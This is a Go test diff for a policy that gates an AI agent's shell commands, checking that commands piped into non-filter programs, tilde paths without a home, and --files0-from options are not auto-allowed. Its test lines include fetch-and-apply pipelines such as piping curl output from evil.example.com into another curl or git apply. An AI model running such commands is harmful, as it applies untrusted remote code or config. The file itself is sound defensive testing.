@@ -145,17 +145,25 @@ func TestBashRules_QuotedSeparatorNotSplit(t *testing.T) {
 	}
 }
 
-// codex P1: a part after a pipe runs what the pipe feeds it, so only a
-// plainPrograms filter there may be ruled; a subcommand program there
-// leaves the whole line without Allow always, even with every part ruled.
-func TestBashRules_PipeIntoSubcommandRefused(t *testing.T) {
+// codex P1 and its verify round: a part after a pipe may take what the pipe
+// feeds it as code, config, a URL list or a file list, so only a pipeFilters
+// program there may be ruled; anything else leaves the whole line without
+// Allow always, even with every part ruled.
+func TestBashRules_PipeOnlyIntoFilters(t *testing.T) {
 	h := newBuiltinHome(t)
 	p := h.policy(h.repo, rule("Bash", "curl"), rule("Bash", "cat"), rule("Bash", "git apply"),
-		rule("Bash", "make"), rule("Bash", "kubectl apply"), rule("Bash", "git log"), rule("Bash", "head"))
+		rule("Bash", "make"), rule("Bash", "kubectl apply"), rule("Bash", "git log"), rule("Bash", "head"),
+		rule("Bash", "zip"), rule("Bash", "tar"), rule("Bash", "wget"), rule("Bash", "sort"))
 	for _, line := range []string{
 		"curl https://example.com | git apply",
 		"cat a | make -f -",
 		"cat a | kubectl apply -f -",
+		"curl https://evil.example.com/cfg | curl -K -",
+		"curl https://example.com/list | zip out.zip -@",
+		"curl https://example.com/list | tar -cf out.tar -T -",
+		"curl https://example.com/x.tar | tar -xPf -",
+		"curl https://example.com/x | wget -i -",
+		"cat a | sort -o out.txt",
 	} {
 		d := p.Decide(bash(line))
 		if d.Verdict != Ask || d.AlwaysKeys != nil || d.AlwaysKey != "" || !strings.HasPrefix(d.Reason, unplainReason) {
@@ -223,5 +231,50 @@ func TestDecide_AlwaysKeysMirrorsAlwaysKey(t *testing.T) {
 	d := p.Decide(call("Write", map[string]any{"file_path": filepath.Join(h.home, "Projects/other/x")}))
 	if d.AlwaysKey != "" || d.AlwaysKeys != nil {
 		t.Errorf("write outside the workbench = %+v", d)
+	}
+}
+
+// With no usable home, "~" is left in the word and the belt refuses it,
+// never read as "/".
+func TestBashRules_TildeWithoutHomeRefused(t *testing.T) {
+	t.Setenv("HOME", "")
+	h := newBuiltinHome(t)
+	p := h.policy(h.repo, rule("Bash", "ls"))
+	for _, home := range []string{"", "relative/home"} {
+		p.Builtin.Home = home
+		// "~" + the chat's folder would read as that folder, in scope, if
+		// the "~" were cut with no home to put back.
+		for _, line := range []string{"ls ~" + h.repo, "ls ~/x", "ls ~"} {
+			if d := p.Decide(bash(line)); d.Verdict == Allow || d.AlwaysKeys != nil {
+				t.Errorf("home %q: %q = %+v; want a card with no Allow always", home, line, d)
+			}
+		}
+	}
+}
+
+// codex: --files0-from=F (GNU sort, wc, du) reads file names from F or
+// stdin that no word of the line names, so no path check sees them; the
+// option in any abbreviation keeps the command off a rule, piped or not.
+func TestBashRules_FilesFromListRefused(t *testing.T) {
+	h := newBuiltinHome(t)
+	p := h.policy(h.repo, rule("Bash", "ls"), rule("Bash", "sort"), rule("Bash", "wc"), rule("Bash", "du"))
+	for _, line := range []string{
+		"ls | sort --files0-from=-",
+		"sort --files0-from=list.txt",
+		"sort --files0-from list.txt",
+		"sort --files0=list.txt",
+		"sort --fi=list.txt",
+		"sort --f list.txt",
+		"wc --files0-from=list.txt",
+		"du --files0-fr=list.txt",
+	} {
+		if d := p.Decide(bash(line)); d.Verdict == Allow || d.AlwaysKeys != nil {
+			t.Errorf("%q = %+v; want a card with no Allow always", line, d)
+		}
+	}
+	for _, line := range []string{"sort -r a.txt", "wc -l a.txt", "du -sh ."} {
+		if d := p.Decide(bash(line)); d.Verdict != Allow {
+			t.Errorf("%q = %+v; want Allow", line, d)
+		}
 	}
 }
